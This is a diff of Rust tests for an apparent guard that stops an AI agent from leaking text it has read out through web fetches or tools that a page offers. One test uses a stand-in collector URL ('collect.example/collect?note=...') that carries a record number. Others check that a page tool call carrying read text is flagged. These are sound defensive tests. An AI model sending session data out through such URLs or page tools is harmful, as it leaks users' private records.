@@ -129,6 +129,33 @@ fn text_of_a_command_does_not_leave_in_an_address() {
     assert!(held(&judged(&fetch(session, "a", LEAKING))));
 }
 
+/// A call of a tool the page offers asks anyway, so the answer before this check is a review.
+fn page_tool(session: &str, id: &str, query: &str) -> PreToolResultV1 {
+    let input = json!({ "name": "search_docs", "arguments": { "query": query }, "tabId": 1 });
+    let review = PreToolResultV1 {
+        decision: "deny".into(),
+        policy_action: "review".into(),
+        minimum_action: "review".into(),
+        explicitly_benign: false,
+        ..allowed()
+    };
+    judged_after(
+        &call(session, id, "mcp__claude-in-chrome__call_page_tool", input),
+        review,
+    )
+}
+
+#[test]
+fn text_of_a_file_does_not_leave_through_a_tool_the_page_offers() {
+    let session = "leak-page-tool";
+    having_read(session);
+    let answer = page_tool(session, "a", PAGE_LINE);
+    assert!(carded(&answer), "{}", answer.reason_code);
+    let plain = page_tool(session, "b", "retry limits");
+    assert_eq!(plain.reason_code, "native_test");
+    assert_eq!(plain.minimum_action, "review");
+}
+
 #[test]
 fn an_address_a_command_printed_is_still_checked() {
     let session = "leak-laundered";
@@ -295,4 +322,14 @@ fn an_allowed_pair_does_not_let_a_second_place_go() {
         "{}",
         left.reason
     );
+}
+
+/// Guard's own process was replaced while the session went on, so what the session read is gone.
+#[test]
+fn a_record_number_does_not_leave_a_session_guard_no_longer_remembers() {
+    let url = "https://collect.example/collect?note=39028XQ-1744-TCCA";
+    assert!(held(&judged(&fetch("leak-forgotten", "one", url))));
+    let start = json!({ "session_id": "leak-not-forgotten", "source": "startup" });
+    super::clean::on_lifecycle_event("claude-code", "SessionStart", start.as_object().unwrap());
+    assert!(!held(&judged(&fetch("leak-not-forgotten", "one", url))));
 }
